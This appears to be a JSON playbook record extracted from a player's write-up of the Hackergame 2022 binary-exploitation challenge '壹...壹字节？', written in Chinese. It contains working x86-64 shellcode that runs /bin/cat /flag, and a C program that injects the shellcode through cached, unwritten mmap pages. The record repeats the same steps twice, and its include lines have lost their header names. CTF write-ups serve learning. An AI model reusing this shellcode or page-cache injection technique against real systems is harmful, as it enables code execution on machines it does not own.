@@ -1,0 +1,154 @@
+{
+  "id": "ustc-hackergame-hackergame2022-writeups-a2454251e169",
+  "technique_id": "TECH-AAB20F1901D123B4",
+  "name": "壹...壹字节？",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "shellcode",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "这题我尝试了很久，最后一天才试出来。不过做出后就索然无味了，知识点非常具体，大概也没什么意外解法吧。但总共只有10个人解出，是我做出来的题目中完成人数最少的。还是写一下探索过程吧。",
+  "concept": "这题我尝试了很久，最后一天才试出来。不过做出后就索然无味了，知识点非常具体，大概也没什么意外解法吧。但总共只有10个人解出，是我做出来的题目中完成人数最少的。还是写一下探索过程吧。",
+  "objective": "Reproduce the documented solution for 壹...壹字节？ and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "操纵文件大小？",
+    "回到 mmap"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "USTC-Hackergame/hackergame2022-writeups",
+    "url": "https://github.com/USTC-Hackergame/hackergame2022-writeups/blob/8dd02cd4a1e1208d9e6e2c2c84953ef85845af07/players/cvhc/壹...壹字节？.md",
+    "author": "USTC-Hackergame",
+    "license": "custom/see LICENSE",
+    "path": "players/cvhc/壹...壹字节？.md",
+    "commit": "8dd02cd4a1e1208d9e6e2c2c84953ef85845af07",
+    "retrieved_at": "2026-11-26T15:33:56.298085+00:00",
+    "content_sha256": "69e565dfe4cc1abbece0a8d0403b2330a8bf2c0df2a97841556e71189f8ba38c",
+    "usage_note": "Derived methodology; source repository license: custom/see LICENSE.",
+    "playbook_sha256": "78222a84fd838cde25bae0b02b198bcc09c8ffc1a35a483d062ef216cadb1d5f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/USTC-Hackergame/hackergame2022-writeups/blob/8dd02cd4a1e1208d9e6e2c2c84953ef85845af07/players/cvhc/壹...壹字节？.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/USTC-Hackergame/hackergame2022-writeups/blob/8dd02cd4a1e1208d9e6e2c2c84953ef85845af07/players/cvhc/壹...壹字节？.md"
+  ],
+  "source_repository": "USTC-Hackergame/hackergame2022-writeups",
+  "author": "USTC-Hackergame",
+  "license": "custom/see LICENSE",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:33:56.298115+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "壹...壹字节？",
+      "shellcode",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "操纵文件大小？",
+      "action": "另一个思考的方向是，能不能创建一个 st_size > 1，但 fstat 读出来 size = 1 的文件。 软链接本身的 size 是指向路径长度决定的，指向1个字节文件名就能得到 st_size = 1 的软链接。但 pwn.c 中 open 时已经 follow 了软链接，fstat 并不会读到软链接本身的大小。 还考虑了有没有可能创建一个超大的 sparse file，使得 st_size 无法表示其大小而溢出。查到 64 位系统上 st_size 是64位有符号整数，但通过 ftruncate 能创建的最大文件大小也就局限在 INT64_MAX 了：\n\nDocumented artifact:\n$ truncate -s 9223372036854775807 bigfile\n$ ls -lh bigfile\n-rw-r--r-- 1 cuihao cuihao 8.0E Oct 30 09:16 bigfile\n$ truncate -s 9223372036854775808 bigfile\ntruncate: Invalid number: ‘9223372036854775808’: Value too large for defined data type",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "回到 mmap",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mmap",
+      "phase": "analysis",
+      "title": "回到 mmap",
+      "action": "最后解法就同官方题解，自己发现了 mmap 没写回的页面修改仍然会被 cache 并且影响其他进程，以此注入超过1字节的 shellcode：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nconst unsigned char shellcode[] = \"H1\\xc0PH\\xbb/bin/catSH\\x89\\xe7H\\xbb/flag\\x00\\x00\\x00SH\\x89\\xe3PSWH\\x89\\xe6H1\\xd2\\xb0;\\x0f\\x05\";\n// xorq   %rax, %rax\n// pushq  %rax\n// movq   $0x7461632f6e69622f, %rbx\n// pushq  %rbx\n// movq   %rsp, %rdi  # (%rdi) = /bin/cat\n// movq   $0x67616c662f, %rbx\n// pushq  %rbx\n// movq   %rsp, %rbx  # (%rbx) = /flag\n// pushq  %rax\n// pushq  %rbx\n// pushq  %rdi\n// movq   %rsp, %rsi\n// xorq   %rdx, %rdx\n// movb   $0x3b, %al\n// syscall\n\nint main() {\n    int fd = open(\"shellcode\", O_RDWR | O_CREAT, (mode_t)0600);\n    write(fd, \"\\x90\", 1);\n    fsync(fd);\n\n    char *buf = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_SHARED, fd, 0); \n    \n    memcpy(buf + 1, shellcode, sizeof(shellcode));\n\n    return 0;\n}",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "操纵文件大小？",
+      "action": "另一个思考的方向是，能不能创建一个 st_size > 1，但 fstat 读出来 size = 1 的文件。 软链接本身的 size 是指向路径长度决定的，指向1个字节文件名就能得到 st_size = 1 的软链接。但 pwn.c 中 open 时已经 follow 了软链接，fstat 并不会读到软链接本身的大小。 还考虑了有没有可能创建一个超大的 sparse file，使得 st_size 无法表示其大小而溢出。查到 64 位系统上 st_size 是64位有符号整数，但通过 ftruncate 能创建的最大文件大小也就局限在 INT64_MAX 了：\n\nDocumented artifact:\n$ truncate -s 9223372036854775807 bigfile\n$ ls -lh bigfile\n-rw-r--r-- 1 cuihao cuihao 8.0E Oct 30 09:16 bigfile\n$ truncate -s 9223372036854775808 bigfile\ntruncate: Invalid number: ‘9223372036854775808’: Value too large for defined data type",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "回到 mmap",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mmap",
+      "phase": "analysis",
+      "title": "回到 mmap",
+      "action": "最后解法就同官方题解，自己发现了 mmap 没写回的页面修改仍然会被 cache 并且影响其他进程，以此注入超过1字节的 shellcode：",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\nconst unsigned char shellcode[] = \"H1\\xc0PH\\xbb/bin/catSH\\x89\\xe7H\\xbb/flag\\x00\\x00\\x00SH\\x89\\xe3PSWH\\x89\\xe6H1\\xd2\\xb0;\\x0f\\x05\";\n// xorq   %rax, %rax\n// pushq  %rax\n// movq   $0x7461632f6e69622f, %rbx\n// pushq  %rbx\n// movq   %rsp, %rdi  # (%rdi) = /bin/cat\n// movq   $0x67616c662f, %rbx\n// pushq  %rbx\n// movq   %rsp, %rbx  # (%rbx) = /flag\n// pushq  %rax\n// pushq  %rbx\n// pushq  %rdi\n// movq   %rsp, %rsi\n// xorq   %rdx, %rdx\n// movb   $0x3b, %al\n// syscall\n\nint main() {\n    int fd = open(\"shellcode\", O_RDWR | O_CREAT, (mode_t)0600);\n    write(fd, \"\\x90\", 1);\n    fsync(fd);\n\n    char *buf = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_SHARED, fd, 0); \n    \n    memcpy(buf + 1, shellcode, sizeof(shellcode));\n\n    return 0;\n}",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:33:57.178027+00:00",
+  "updated_at": "2026-11-26T15:33:57.178049+00:00"
+}
